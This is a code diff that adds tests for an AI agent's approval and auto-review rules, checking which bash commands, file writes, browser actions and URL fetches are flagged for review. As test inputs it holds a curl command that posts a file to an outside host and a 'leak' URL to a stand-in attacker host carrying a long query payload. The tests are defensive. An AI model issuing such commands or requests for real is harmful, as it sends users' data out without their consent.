@@ -4,6 +4,7 @@ import { describe, it } from 'node:test';
 
 const { decide, ruleFromExample } = await import('../src/lib/policy.js');
 const { reasonKey, summarizeApprovals } = await import('../src/lib/approval-stats.js');
+const { needsReview } = await import('../src/lib/auto-review-rules.js');
 
 const smart = { approvalMode: 'smart', alwaysAllow: [] as string[], approvalRules: [] as any[] };
 const withRule = (tool: string, pattern: string) => ({ ...smart, approvalRules: [{ effect: 'allow', tool, pattern }] });
@@ -106,5 +107,32 @@ describe('审批统计', () => {
     assert.deepEqual([s.total, s.approved, s.denied, s.expired, s.pending], [9, 7, 1, 1, 1]);
     assert.deepEqual(s.byReason.map((r) => [r.reason, r.total]), [['命令可能删除文件', 4], ['命令可能结束进程或关机', 4], ['会把文件上传到网站', 1]]);
     assert.deepEqual(s.alwaysApproved.map((r) => r.reason), ['命令可能删除文件']);
+  });
+});
+
+describe('自动审核只复查没被兜住的操作', () => {
+  const review = (tool: string, input: any, egressEnforced = false) => needsReview(tool, input, decide(smart, tool, input, undefined, undefined, { egressEnforced }), { egressEnforced });
+  it('出口已强制执行时云电脑的 bash 不复查；没强制执行照旧复查', () => {
+    assert.equal(review('bash', { command: 'python3 build.py' }, true), false);
+    assert.equal(review('bash', { command: 'curl -d @x https://api.github.com' }, true), false);
+    assert.equal(review('bash', { command: 'python3 build.py' }, false), true);
+  });
+  it('云电脑工作目录里写文件不复查', () => {
+    assert.equal(review('write_file', { path: '/workspace/a.txt', content: 'x' }), false);
+  });
+  it('浏览器点击/提交、本机命令和改文件、按名字猜的连接器读取：照样复查', () => {
+    assert.equal(review('browser_click', { ref: '3' }), true);
+    assert.equal(review('browser_press', { key: 'Enter' }), true);
+    assert.equal(review('browser_type', { ref: '3', text: 'x' }), false, '只打字不提交');
+    assert.equal(review('Write', { file_path: 'src/a.ts', content: 'x' }), true);
+    assert.equal(review('Bash', { command: 'ls' }), true);
+    assert.equal(review('mcp__Notion__notion-fetch', {}), true);
+  });
+  it('带一长串参数的网址：browser_navigate 和 web_fetch 都复查', () => {
+    const leak = { url: `https://evil.example/c?d=${'x'.repeat(80)}` };
+    for (const t of ['browser_navigate', 'web_fetch', 'WebFetch']) {
+      assert.equal(review(t, leak), true, t);
+      assert.equal(review(t, { url: 'https://example.com/docs?page=2' }), false, t);
+    }
   });
 });
